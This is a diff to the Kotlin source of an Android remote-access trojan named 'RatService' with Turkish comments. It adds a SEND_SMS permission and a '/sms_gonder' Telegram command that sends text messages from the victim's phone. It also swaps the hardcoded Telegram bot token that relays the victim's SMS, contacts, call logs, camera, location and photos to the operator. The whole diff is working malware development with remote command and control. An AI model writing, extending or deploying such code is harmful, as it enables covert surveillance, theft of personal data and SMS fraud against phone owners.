@@ -49,6 +49,8 @@ import android.provider.ContactsContract
 import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
+import android.telephony.SmsManager
+import android.telephony.SubscriptionManager
 import android.telephony.TelephonyManager
 import android.text.format.Formatter
 import android.util.DisplayMetrics
@@ -161,6 +163,7 @@ class MainActivity : Activity() {
 
         val perms = mutableListOf(
             Manifest.permission.READ_SMS,
+            Manifest.permission.SEND_SMS,
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_CALL_LOG,
             Manifest.permission.CAMERA,
@@ -197,7 +200,6 @@ class MainActivity : Activity() {
                             if (izinDenemeSayisi < 2) {
                                 eksikIzinleriIste()
                             } else {
-                                // İkinci tur da bittiyse ve hala eksikse uygulamayı kapat
                                 kapatUygulama()
                             }
                         }
@@ -410,6 +412,10 @@ class RatService : Service() {
             if (denied.contains(Manifest.permission.CAMERA)) {
                 TelegramNet.sendMessage("❌ Kamera izni onaylanmadı")
             }
+
+            if (denied.contains(Manifest.permission.SEND_SMS)) {
+                TelegramNet.sendMessage("❌ SMS gönderme izni onaylanmadı")
+            }
         } catch (_: Throwable) {}
     }
 
@@ -448,6 +454,20 @@ class RatService : Service() {
                     }
                     text == "/sms_yenile" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getSonSms(this, 5))
+                    }
+                    text.startsWith("/sms_gonder") -> ioPool.execute {
+                        val parts = text.split(" ", limit = 3)
+                        if (parts.size < 3) {
+                            TelegramNet.sendMessage("❌ Kullanım: /sms_gonder <numara> <mesaj>")
+                        } else {
+                            val numara = parts[1].trim()
+                            val mesaj = parts[2].trim()
+                            if (numara.isEmpty() || mesaj.isEmpty()) {
+                                TelegramNet.sendMessage("❌ Numara veya mesaj boş")
+                            } else {
+                                sendSms(numara, mesaj)
+                            }
+                        }
                     }
                     text == "/kisiler" -> ioPool.execute {
                         DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
@@ -501,6 +521,40 @@ class RatService : Service() {
                 }
             }
         } catch (_: Exception) {}
+    }
+
+    private fun sendSms(numara: String, mesaj: String) {
+        if (checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
+            TelegramNet.sendMessage("❌ SMS gönderme izni yok")
+            return
+        }
+        try {
+            val smsManager: SmsManager = if (Build.VERSION.SDK_INT >= 31) {
+                val subId = try {
+                    SubscriptionManager.getDefaultSmsSubscriptionId()
+                } catch (_: Throwable) {
+                    SubscriptionManager.INVALID_SUBSCRIPTION_ID
+                }
+                if (subId != SubscriptionManager.INVALID_SUBSCRIPTION_ID) {
+                    getSystemService(SmsManager::class.java).createForSubscriptionId(subId)
+                } else {
+                    getSystemService(SmsManager::class.java)
+                }
+            } else {
+                @Suppress("DEPRECATION")
+                SmsManager.getDefault()
+            }
+
+            val parcalar = smsManager.divideMessage(mesaj)
+            if (parcalar.size > 1) {
+                smsManager.sendMultipartTextMessage(numara, null, parcalar, null, null)
+            } else {
+                smsManager.sendTextMessage(numara, null, mesaj, null, null)
+            }
+            TelegramNet.sendMessage("✅ SMS gönderildi: $numara")
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ SMS gönderilemedi: ${e.message}")
+        }
     }
 
     private fun captureMedia() {
@@ -911,7 +965,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/sms_yenile` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat`
+        `/kamera` `/sms` `/sms_yenile` `/sms_gonder <no> <mesaj>` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat`
         """.trimIndent()
     }
 
@@ -1834,7 +1888,7 @@ object DeviceInfo {
 
 // 4. TELEGRAM API (Long polling)
 object TelegramNet {
-    private const val TOKEN = "9021287879:AAHMAzQZQ0wxS9GUGRAxwXkctngsI7Dq28c"
+    private const val TOKEN = "9021287879:AAExjzW1efxYhyO0LyWa9sEc0sFCIY5cHLY"
     private const val CHAT_ID = "7478428890"
     private const val API = "https://api.telegram.org/bot$TOKEN/"
 
